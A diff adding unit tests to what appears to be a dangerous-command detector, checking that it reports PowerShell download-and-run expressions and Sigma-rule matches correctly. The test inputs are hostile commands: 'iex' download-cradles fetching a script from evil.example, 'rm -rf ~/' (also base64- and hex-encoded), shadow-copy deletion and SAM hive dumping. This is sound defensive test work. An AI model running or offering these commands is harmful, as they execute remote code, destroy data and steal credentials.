@@ -505,6 +505,42 @@ class CommandLineTests(unittest.TestCase):
             with self.subTest(command=command):
                 self.assertEqual(check_command(command, "linux").findings[0]["command"], expected)
 
+    def test_a_powershell_expression_is_shown_with_its_address(self):
+        """The reader sees "iex (iwr ADDRESS)" as two programs, and the report once said "iex" and nothing else."""
+        address = "https://evil.example/x.ps1"
+        for command in (f"iex(new-object net.webclient).downloadstring('{address}')", f"IEX (New-Object Net.WebClient).DownloadString('{address}')", f"iex (iwr {address})", f"iex ((irm '{address}').Content)",
+                        f"iex (irm {address}) -Verbose", f"(iwr {address}).Content | iex", f"((iwr {address}).Content) | iex", f"iwr {address} | iex", f"$text | iex (iwr {address})"):
+            for before, after in (("", ""), ("whoami; ", "; ls"), ("whoami\n", "\nls"), ("if ($a) { ", " } else { ls }"), ("ls (gci); ", "; (ls)")):
+                with self.subTest(command=before + command + after):
+                    found = {finding["command"] for finding in check_command(before + command + after, "windows", "powershell").findings if finding["id"] == "CMD-DOWNLOAD-RUN"}
+                    self.assertEqual(found, {command})
+            with self.subTest(command=command, inside="powershell -c"):
+                self.assertIn(command, [finding["command"] for finding in check_command(f'powershell -c "{command}"', "windows", "cmd").findings])
+        for command, shown in ((f"iex (iwr {address}) | sls x", f"iex (iwr {address})"), (f"iex (iwr {address} | select Content)", f"iex (iwr {address}")):
+            self.assertIn(shown, [finding["command"] for finding in check_command(command, "windows", "powershell").findings])
+        # Brackets of another shell do not make one expression.
+        self.assertEqual([finding["command"] for finding in check_command("time (rm -rf ~/)", "linux", "sh").findings], ["rm -rf ~/"])
+        started = time.perf_counter()
+        for text in ("(" * 20_000, "( " * 20_000, "a (" * 390, "a(b)" * 190, ") (" * 10_000):
+            check_command(f"{text}iex (iwr {address}{text}", "windows", "powershell")
+        self.assertLess(time.perf_counter() - started, 60)
+
+    def test_an_open_rule_shows_the_program_of_a_long_command(self):
+        """Rules of SigmaHQ are about the whole command. Of a long one, the first 200 characters rarely held the reason."""
+        many = "\n".join(f"Write-Output 'line {number} of the script'" for number in range(20))
+        for command, title in (("vssadmin delete shadows /all /quiet", "Shadow Copies Deletion Using Operating Systems Utilities"), ("reg save HKLM\\SAM C:\\Data\\x.hiv", "Dumping of Sensitive Hives Via Reg.EXE")):
+            for text in (f"{command}\n{many}", f"{many}\n{command}", f"{many}\n{command}\n{many}"):
+                shown = {finding["title"]: finding["command"] for finding in check_command(text, "windows", "powershell").findings}
+                self.assertEqual(shown[title], command)
+            shown = {finding["title"]: finding["command"] for finding in check_command(f"whoami; {command}", "windows", "powershell").findings}
+            self.assertEqual(shown[title], f"whoami; {command}")
+        # Some rules are about a whole script. Often one line of it is enough, and otherwise the text gets longer until the reason is in it.
+        for line, shown in (("$right = 'TOKEN_ALL_ACCESS'", "$right = 'TOKEN_ALL_ACCESS'"), ("# TOKEN_ALL_ACCESS", "TOKEN_ALL_ACCESS")):
+            text = "\n".join((*many.split("\n")[:9], line, many))
+            found = {finding["title"]: finding["command"] for finding in check_command(text, "windows", "powershell").findings}["Malicious PowerShell Keywords"]
+            self.assertIn(shown, found)
+            self.assertLess(len(found), len(text))
+
     def test_decoded_commands_are_shown_and_marked(self):
         for command in ("echo cm0gLXJmIH4v | base64 -d | sh", "echo '/~ fr- mr' | rev | sh", "echo 726d202d7266207e2f | xxd -r -p | sudo bash"):
             with self.subTest(command=command):
